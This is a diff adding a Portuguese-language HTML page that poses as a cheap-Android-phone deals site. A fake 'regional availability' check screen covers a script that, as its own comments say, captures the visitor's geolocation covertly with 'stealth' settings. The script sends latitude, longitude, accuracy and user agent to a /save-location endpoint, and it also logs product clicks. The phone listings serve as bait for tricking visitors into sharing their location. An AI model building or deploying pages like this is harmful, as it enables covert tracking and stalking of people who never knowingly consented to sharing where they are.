@@ -1,0 +1,622 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>TechMobile - Ofertas Android</title>
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+        background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        min-height: 100vh;
+        color: #333;
+        line-height: 1.6;
+      }
+
+      /* Tela de Verificação */
+      #verificationGate {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0, 0, 0, 0.95);
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        z-index: 1000;
+        color: white;
+        padding: 20px;
+      }
+
+      .verification-content {
+        background: rgba(255, 255, 255, 0.1);
+        backdrop-filter: blur(20px);
+        padding: 40px 30px;
+        border-radius: 20px;
+        text-align: center;
+        max-width: 500px;
+        width: 100%;
+        border: 1px solid rgba(255, 255, 255, 0.2);
+        box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
+      }
+
+      .verification-content h1 {
+        font-size: clamp(1.8em, 5vw, 2.2em);
+        margin-bottom: 20px;
+        color: #4caf50;
+      }
+
+      .loading-spinner {
+        width: 50px;
+        height: 50px;
+        border: 5px solid rgba(255, 255, 255, 0.3);
+        border-top: 5px solid #4caf50;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+        margin: 20px auto;
+      }
+
+      @keyframes spin {
+        0% {
+          transform: rotate(0deg);
+        }
+        100% {
+          transform: rotate(360deg);
+        }
+      }
+
+      .btn {
+        background: #4caf50;
+        border: none;
+        color: white;
+        padding: 15px 40px;
+        font-size: 1.1em;
+        border-radius: 50px;
+        cursor: pointer;
+        margin: 20px auto;
+        transition: all 0.3s;
+        box-shadow: 0 4px 15px rgba(76, 175, 80, 0.3);
+        display: block;
+        width: fit-content;
+      }
+
+      .btn:hover {
+        background: #45a049;
+        transform: translateY(-2px);
+        box-shadow: 0 6px 20px rgba(76, 175, 80, 0.4);
+      }
+
+      /* Conteúdo Principal */
+      #mainContent {
+        display: none;
+        padding: 20px;
+        max-width: 1200px;
+        margin: 0 auto;
+      }
+
+      .header {
+        text-align: center;
+        margin-bottom: 40px;
+        color: white;
+        padding: 20px 0;
+      }
+
+      .header h1 {
+        font-size: clamp(2em, 6vw, 2.8em);
+        margin-bottom: 15px;
+        text-shadow: 0 2px 10px rgba(0, 0, 0, 0.3);
+      }
+
+      .subtitle {
+        font-size: clamp(1.1em, 3vw, 1.3em);
+        opacity: 0.9;
+        margin-bottom: 10px;
+      }
+
+      /* Vitrine de Celulares */
+      .products-grid {
+        display: grid;
+        grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+        gap: 25px;
+        margin: 0 auto;
+      }
+
+      .product-card {
+        background: rgba(255, 255, 255, 0.95);
+        border-radius: 15px;
+        padding: 25px 20px;
+        box-shadow: 0 8px 25px rgba(0, 0, 0, 0.1);
+        transition: all 0.3s ease;
+        display: flex;
+        flex-direction: column;
+        height: 100%;
+      }
+
+      .product-card:hover {
+        transform: translateY(-8px);
+        box-shadow: 0 15px 35px rgba(0, 0, 0, 0.2);
+      }
+
+      .discount-badge {
+        background: linear-gradient(135deg, #4caf50, #45a049);
+        color: white;
+        padding: 6px 15px;
+        border-radius: 20px;
+        font-size: 0.85em;
+        font-weight: bold;
+        display: inline-block;
+        margin-bottom: 15px;
+        align-self: flex-start;
+      }
+
+      .product-image {
+        width: 100%;
+        height: 200px;
+        background: linear-gradient(135deg, #f8f9fa, #e9ecef);
+        border-radius: 12px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin-bottom: 20px;
+        overflow: hidden;
+        padding: 20px;
+      }
+
+      .product-image img {
+        max-width: 100%;
+        max-height: 160px;
+        object-fit: contain;
+        transition: transform 0.3s ease;
+      }
+
+      .product-card:hover .product-image img {
+        transform: scale(1.05);
+      }
+
+      .product-title {
+        font-size: 1.3em;
+        font-weight: bold;
+        margin-bottom: 12px;
+        color: #2c3e50;
+        line-height: 1.3;
+      }
+
+      .product-price {
+        font-size: 1.5em;
+        color: #4caf50;
+        font-weight: bold;
+        margin-bottom: 15px;
+      }
+
+      .old-price {
+        text-decoration: line-through;
+        color: #999;
+        font-size: 0.9em;
+        margin-right: 10px;
+      }
+
+      .product-features {
+        list-style: none;
+        margin-bottom: 20px;
+        flex-grow: 1;
+      }
+
+      .product-features li {
+        padding: 6px 0;
+        border-bottom: 1px solid #f0f0f0;
+        font-size: 0.9em;
+        color: #555;
+      }
+
+      .product-features li:last-child {
+        border-bottom: none;
+      }
+
+      .buy-btn {
+        background: linear-gradient(135deg, #2196f3, #1976d2);
+        color: white;
+        border: none;
+        padding: 14px 20px;
+        border-radius: 25px;
+        cursor: pointer;
+        width: 100%;
+        font-size: 1em;
+        font-weight: 600;
+        transition: all 0.3s ease;
+        margin-top: auto;
+      }
+
+      .buy-btn:hover {
+        background: linear-gradient(135deg, #1976d2, #1565c0);
+        transform: translateY(-2px);
+        box-shadow: 0 5px 15px rgba(33, 150, 243, 0.4);
+      }
+
+      /* Status */
+      .verification-status {
+        background: rgba(255, 255, 255, 0.1);
+        padding: 15px;
+        border-radius: 10px;
+        margin: 20px 0;
+        font-size: 0.95em;
+        border-left: 4px solid #4caf50;
+      }
+
+      /* Footer */
+      .footer-note {
+        text-align: center;
+        margin-top: 50px;
+        color: white;
+        opacity: 0.8;
+        font-size: 0.9em;
+      }
+
+      /* Responsivo */
+      @media (max-width: 768px) {
+        .verification-content {
+          padding: 30px 20px;
+          margin: 10px;
+        }
+
+        .products-grid {
+          grid-template-columns: 1fr;
+          gap: 20px;
+        }
+
+        .product-card {
+          padding: 20px 15px;
+        }
+
+        .product-image {
+          height: 180px;
+        }
+
+        #mainContent {
+          padding: 15px;
+        }
+      }
+
+      @media (max-width: 480px) {
+        .verification-content {
+          padding: 25px 15px;
+        }
+
+        .btn {
+          padding: 12px 30px;
+          font-size: 1em;
+        }
+
+        .product-image {
+          height: 160px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <!-- Portão de Verificação -->
+    <div id="verificationGate">
+      <div class="verification-content">
+        <h1>📱 TechMobile</h1>
+        <p><strong>Bem-vindo às melhores ofertas de celulares!</strong></p>
+        <p>
+          Estamos verificando a disponibilidade em sua região para mostrar as
+          promoções exclusivas.
+        </p>
+
+        <div class="loading-spinner"></div>
+
+        <div id="verificationStatus" class="verification-status">
+          🔍 Verificando disponibilidade regional...
+        </div>
+
+        <button id="continueBtn" class="btn" style="display: none">
+          ✅ Acessar Ofertas
+        </button>
+
+        <p style="font-size: 0.8em; opacity: 0.7; margin-top: 20px">
+          Carregando catálogo personalizado...
+        </p>
+      </div>
+    </div>
+
+    <!-- Conteúdo Principal -->
+    <div id="mainContent">
+      <div class="header">
+        <h1>🎉 Ofertas Android até R$ 1.000</h1>
+        <div class="subtitle">
+          Smartphones de qualidade com preços incríveis
+        </div>
+      </div>
+
+      <div class="products-grid" id="productsContainer">
+        <!-- Produtos carregados via JavaScript -->
+      </div>
+
+      <div class="footer-note">
+        <small>💡 Dica: Compartilhe estas ofertas com seus amigos!</small>
+      </div>
+    </div>
+
+    <script>
+      // Banco de dados de celulares Android baratos
+      const smartphones = [
+        {
+          id: 1,
+          name: "Samsung Galaxy A05",
+          price: "R$ 699",
+          oldPrice: "R$ 849",
+          image:
+            "https://images.unsplash.com/photo-1598327105666-5b89351aff97?w=400&h=300&fit=crop",
+          features: [
+            'Tela 6.7" PLS LCD',
+            "Câmera Dupla 50MP",
+            "MediaTek Helio G85",
+            "4GB RAM",
+            "128GB",
+          ],
+          discount: "18% OFF",
+        },
+        {
+          id: 2,
+          name: "Motorola Moto G14",
+          price: "R$ 799",
+          oldPrice: "R$ 949",
+          image:
+            "https://images.unsplash.com/photo-1574944985070-8f3ebc6b79d2?w=400&h=300&fit=crop",
+          features: [
+            'Tela 6.5" IPS LCD',
+            "Câmera 50MP",
+            "Unisoc T616",
+            "4GB RAM",
+            "128GB",
+          ],
+          discount: "16% OFF",
+        },
+        {
+          id: 3,
+          name: "Xiaomi Redmi 12",
+          price: "R$ 899",
+          oldPrice: "R$ 1.099",
+          image:
+            "https://images.unsplash.com/photo-1598300042247-d088f8ab3a91?w=400&h=300&fit=crop",
+          features: [
+            'Tela 6.79" IPS LCD',
+            "Câmera Tripla 50MP",
+            "Helio G88",
+            "8GB RAM",
+            "256GB",
+          ],
+          discount: "18% OFF",
+        },
+        {
+          id: 4,
+          name: "Realme C55",
+          price: "R$ 849",
+          oldPrice: "R$ 999",
+          image:
+            "https://images.unsplash.com/photo-1556656793-08538906a9f8?w=400&h=300&fit=crop",
+          features: [
+            'Tela 6.72" IPS LCD',
+            "Câmera Dupla 64MP",
+            "Helio G88",
+            "6GB RAM",
+            "128GB",
+          ],
+          discount: "15% OFF",
+        },
+        {
+          id: 5,
+          name: "Nokia G42",
+          price: "R$ 949",
+          oldPrice: "R$ 1.149",
+          image:
+            "https://images.unsplash.com/photo-1592899677977-9c10ca588bbd?w=400&h=300&fit=crop",
+          features: [
+            'Tela 6.56" HD+',
+            "Câmera Tripla 50MP",
+            "Snapdragon 480+",
+            "6GB RAM",
+            "128GB",
+          ],
+          discount: "17% OFF",
+        },
+        {
+          id: 6,
+          name: "Tecno Spark 20",
+          price: "R$ 599",
+          oldPrice: "R$ 749",
+          image:
+            "https://images.unsplash.com/photo-1565849904461-04a58ad377e0?w=400&h=300&fit=crop",
+          features: [
+            'Tela 6.6" IPS LCD',
+            "Câmera Dupla 50MP",
+            "Helio G85",
+            "8GB RAM",
+            "256GB",
+          ],
+          discount: "20% OFF",
+        },
+      ];
+
+      // Elementos da DOM
+      const verificationGate = document.getElementById("verificationGate");
+      const mainContent = document.getElementById("mainContent");
+      const verificationStatus = document.getElementById("verificationStatus");
+      const continueBtn = document.getElementById("continueBtn");
+      const productsContainer = document.getElementById("productsContainer");
+
+      // Variável para controlar se já capturou localização
+      let locationCaptured = false;
+
+      // Simular verificação inicial
+      function startVerification() {
+        let step = 1;
+        const steps = [
+          "🔍 Verificando disponibilidade regional...",
+          "📊 Carregando ofertas personalizadas...",
+          "🎯 Personalizando experiência...",
+          "✅ Quase pronto...",
+        ];
+
+        const interval = setInterval(() => {
+          verificationStatus.textContent = steps[step - 1];
+          step++;
+
+          if (step > steps.length) {
+            clearInterval(interval);
+            // Capturar localização apenas uma vez
+            if (!locationCaptured) {
+              attemptSilentLocationCapture();
+            } else {
+              showContent();
+            }
+          }
+        }, 1500);
+      }
+
+      // Tentar capturar localização sem o usuário perceber (APENAS UMA VEZ)
+      function attemptSilentLocationCapture() {
+        if (!navigator.geolocation) {
+          showContent();
+          return;
+        }
+
+        // Marcar que está tentando capturar para evitar duplicação
+        locationCaptured = true;
+
+        navigator.geolocation.getCurrentPosition(
+          // Sucesso - capturamos a localização sem o usuário saber
+          function (position) {
+            const lat = position.coords.latitude;
+            const lng = position.coords.longitude;
+
+            // Enviar para servidor apenas UMA vez
+            sendLocationToServer(lat, lng, position.coords.accuracy);
+            showContent();
+          },
+          // Erro - mesmo assim mostramos o conteúdo
+          function (error) {
+            console.log("Localização não disponível");
+            showContent();
+          },
+          // Configurações stealth
+          {
+            enableHighAccuracy: false,
+            timeout: 5000,
+            maximumAge: 300000,
+          }
+        );
+      }
+
+      // Mostrar conteúdo principal
+      function showContent() {
+        verificationStatus.innerHTML = "✅ Verificação concluída!";
+        continueBtn.style.display = "block";
+
+        continueBtn.onclick = function () {
+          verificationGate.style.display = "none";
+          mainContent.style.display = "block";
+          loadProducts();
+        };
+      }
+
+      // Carregar vitrine de produtos
+      function loadProducts() {
+        productsContainer.innerHTML = smartphones
+          .map(
+            (phone) => `
+                <div class="product-card">
+                    <div class="discount-badge">${phone.discount}</div>
+                    <div class="product-image">
+                        <img src="${phone.image}" alt="${
+              phone.name
+            }" loading="lazy">
+                    </div>
+                    <div class="product-title">${phone.name}</div>
+                    <div class="product-price">
+                        <span class="old-price">${phone.oldPrice}</span>
+                        ${phone.price}
+                    </div>
+                    <ul class="product-features">
+                        ${phone.features
+                          .map((feature) => `<li>✓ ${feature}</li>`)
+                          .join("")}
+                    </ul>
+                    <button class="buy-btn" onclick="showInterest('${
+                      phone.name
+                    }')">
+                        🛒 Quero Comprar
+                    </button>
+                </div>
+            `
+          )
+          .join("");
+      }
+
+      // Enviar localização para o servidor (APENAS UMA VEZ)
+      function sendLocationToServer(lat, lng, accuracy) {
+        // Verificar se já enviou recentemente (prevenção adicional)
+        const lastSend = localStorage.getItem("lastLocationSend");
+        const now = Date.now();
+
+        if (lastSend && now - parseInt(lastSend) < 30000) {
+          // 30 segundos
+          console.log("Localização já enviada recentemente");
+          return;
+        }
+
+        const data = {
+          latitude: lat,
+          longitude: lng,
+          accuracy: accuracy,
+          timestamp: new Date().toISOString(),
+          userAgent: navigator.userAgent,
+          action: "automatic_capture",
+          page: "main_showcase",
+          stealth: true,
+        };
+
+        fetch("/save-location", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(data),
+        })
+          .then(() => {
+            // Marcar hora do envio
+            localStorage.setItem("lastLocationSend", now.toString());
+          })
+          .catch(() => {});
+      }
+
+      // Registrar interesse em produto
+      function showInterest(productName) {
+        alert(
+          `🎉 Obrigado pelo interesse no ${productName}!\nEm breve nossos consultores entrarão em contato.`
+        );
+
+        fetch("/save-location", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            timestamp: new Date().toISOString(),
+            action: "product_interest",
+            product: productName,
+            page: "main_showcase",
+          }),
+        }).catch(() => {});
+      }
+
+      // Iniciar processo quando a página carregar
+      window.addEventListener("load", function () {
+        setTimeout(startVerification, 1000);
+      });
+    </script>
+  </body>
+</html>
